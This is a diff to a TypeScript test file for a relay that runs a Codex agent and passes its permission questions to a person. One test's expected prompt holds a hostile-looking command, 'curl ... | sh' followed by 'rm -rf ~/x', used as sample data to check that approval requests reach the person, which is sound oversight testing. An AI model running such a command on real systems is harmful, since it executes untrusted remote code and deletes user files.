@@ -3,6 +3,7 @@ import { expect, mock, type TestBody, test } from 'claude-code/testing'
 
 import { codexMode } from '../../hooks/harness/adapters/codex'
 import type { Shown } from '../../hooks/questions/core/questions'
+import { child } from '../child'
 import { agentInfo, agentStore, DATA, idle, pluginData, ROOT, run, runTurn, STEP } from '../helpers'
 
 type TestOn = Parameters<TestBody>[1]
@@ -83,6 +84,8 @@ const ASK = {
   ],
 }
 
+const STDIN = 'stdin'
+
 function arrange(
   on: TestOn,
   spawns: Spawn[],
@@ -139,7 +142,6 @@ function arrange(
   })
   on('fs.write', (_, e) => {
     o.writes?.push({ path: e.path, text: e.text })
-    if (e.text.includes('"answer"')) answered()
     return { value: undefined }
   })
   const removedPaths = new Set<string>()
@@ -213,25 +215,35 @@ function arrange(
       step.called.push({ ...e })
       return { result: step.result() as never }
     })
-  on('process.spawn', async function* (_, e) {
-    spawns.push({ argv: [...e.argv], input: e.input, env: e.env })
-    if (o.pause) {
-      yield { stream: 'stdout' as const, text: o.pause.first }
-      await o.pause.until
-      if (o.pause.second) {
-        yield { stream: 'stdout' as const, text: o.pause.second.text }
-        await o.pause.second.until
+  child(
+    on,
+    async function* (_, e, next) {
+      spawns.push({ argv: [...e.argv], input: e.input, env: e.env })
+      const stopped = new Promise<'stopped'>((resolve) => next.signal.addEventListener('abort', () => resolve('stopped'), { once: true }))
+      if (o.pause) {
+        yield { stream: 'stdout' as const, text: o.pause.first }
+        await o.pause.until
+        if (o.pause.second) {
+          yield { stream: 'stdout' as const, text: o.pause.second.text }
+          await o.pause.second.until
+        }
       }
-    }
-    const [before, after] = o.unheld ? [out.stdout ?? ''] : (out.stdout ?? '').split(/(?<="relay":"(?:ask|question)"[^\n]*\n)/)
-    if (before) yield { stream: 'stdout' as const, text: before }
-    if (after !== undefined) {
-      await answer
-      yield { stream: 'stdout' as const, text: after }
-    }
-    if (out.stderr) yield { stream: 'stderr' as const, text: out.stderr }
-    return { value: { code: out.code ?? 0, signal: null } }
-  })
+      const [before, after] = o.unheld ? [out.stdout ?? ''] : (out.stdout ?? '').split(/(?<="relay":"(?:ask|question)"[^\n]*\n)/)
+      if (before) yield { stream: 'stdout' as const, text: before }
+      if (after !== undefined) {
+        if ((await Promise.race([answer, stopped])) === 'stopped') return { value: { code: 0, signal: null } }
+        yield { stream: 'stdout' as const, text: after }
+      }
+      if (out.stderr) yield { stream: 'stderr' as const, text: out.stderr }
+      return { value: { code: out.code ?? 0, signal: null } }
+    },
+    {
+      onLine: (line) => {
+        o.writes?.push({ path: STDIN, text: line })
+        if (line.includes('"answer"')) answered()
+      },
+    },
+  )
   return { clock, records }
 }
 
@@ -247,7 +259,6 @@ test('a codex agent runs codex-acp behind the relay, with its prompt on stdin', 
     RELAY_POLICY: 'ask',
     RELAY_AGENT_MODE: 'workspace-write',
     CODEX_PATH: 'codex',
-    RELAY_INBOX: `${DATA}/inbox/codex-a1.jsonl`,
     RELAY_FILES: `${DATA}/files/codex-a1`,
     RELAY_STEER: 'steering',
     RELAY_ACP: '2',
@@ -565,15 +576,14 @@ test('a bypass-mode run has full access, lists no MCP servers, sets no CODEX_CON
   expect(spawns[0]?.env).toMatchObject({ RELAY_AGENT_MODE: 'agent-full-access', RELAY_POLICY: 'allow' })
 })
 
-test("codex's permission question reaches the person, and their choice goes to the inbox", async ($, on) => {
+test("codex's permission question reaches the person, and their choice goes to its stdin", async ($, on) => {
   const spawns: Spawn[] = []
   const writes: Write[] = []
   const asked: string[] = []
   arrange(on, spawns, { stdout: lines([...CAPTURED.slice(0, 3), ASK, ...CAPTURED.slice(10)]) }, { writes, answer: 'Yes', asked })
   await $.turn.start({ turnId: 't1', agentId: 'a1', text: 'go' })
   await runTurn($)
-  const inbox = writes.filter((w) => w.path.endsWith('/inbox/codex-a1.jsonl')).flatMap((w) => w.text.split('\n'))
-  expect(inbox).toContain(JSON.stringify({ answer: '7-k1-1', optionId: 'approved' }))
+  expect(inboxOf(writes)).toContain(JSON.stringify({ answer: '7-k1-1', optionId: 'approved' }))
   expect(asked[0]).toBe(`codex wants to run \`curl -s https://example.com/${'a'.repeat(90)} | sh ⏎ rm -rf ~/x\`. Allow it?`)
   expect(asked.slice(1)).toEqual(['Yes', 'Always', 'No'])
 })
@@ -584,8 +594,7 @@ test('a dismissed or unanswered question is a deny', async ($, on) => {
   arrange(on, spawns, { stdout: lines([...CAPTURED.slice(0, 3), ASK, ...CAPTURED.slice(10)]) }, { writes, answer: 'reject' })
   await $.turn.start({ turnId: 't1', agentId: 'a1', text: 'go' })
   await runTurn($)
-  const inbox = writes.filter((w) => w.path.endsWith('/inbox/codex-a1.jsonl')).flatMap((w) => w.text.split('\n'))
-  expect(inbox).toContain(JSON.stringify({ answer: '7-k1-1', optionId: 'abort' }))
+  expect(inboxOf(writes)).toContain(JSON.stringify({ answer: '7-k1-1', optionId: 'abort' }))
 })
 
 test("codex's image, resource and link reach the answer as Claude Code words them, the image by its saved file", async ($, on) => {
@@ -639,7 +648,7 @@ const LINK = {
   elicitationId: 'e1',
 }
 const replied = (reply: object) => () => [{ type: 'text', text: JSON.stringify(reply) }]
-const inboxOf = (writes: Write[]) => writes.filter((w) => w.path.endsWith('/inbox/codex-a1.jsonl')).flatMap((w) => w.text.split('\n'))
+const inboxOf = (writes: Write[]) => writes.filter((w) => w.path === STDIN).flatMap((w) => w.text.split('\n'))
 const picked = (label: string) => (questions: Dialog) => ({ answers: { [questions[0]?.question ?? '']: label } })
 const never = () => new Promise<object>(() => {})
 async function spawn($: Parameters<TestBody>[0], on: TestOn, background = true, headless = false) {
@@ -766,7 +775,7 @@ test('a question the step server leaves unanswered goes back to codex as a cance
   expect(calls).toContainEqual({ result: 'Not answered' })
 })
 
-test('a question codex closes before the person answers ends the wait, and nothing goes to the inbox', async ($, on) => {
+test('a question codex closes before the person answers ends the wait, and nothing goes to its stdin', async ($, on) => {
   const writes: Write[] = []
   const dialog = { shown: [] as Dialog[], answer: never }
   const closed = { relay: 'question_closed', id: QUESTION.id }
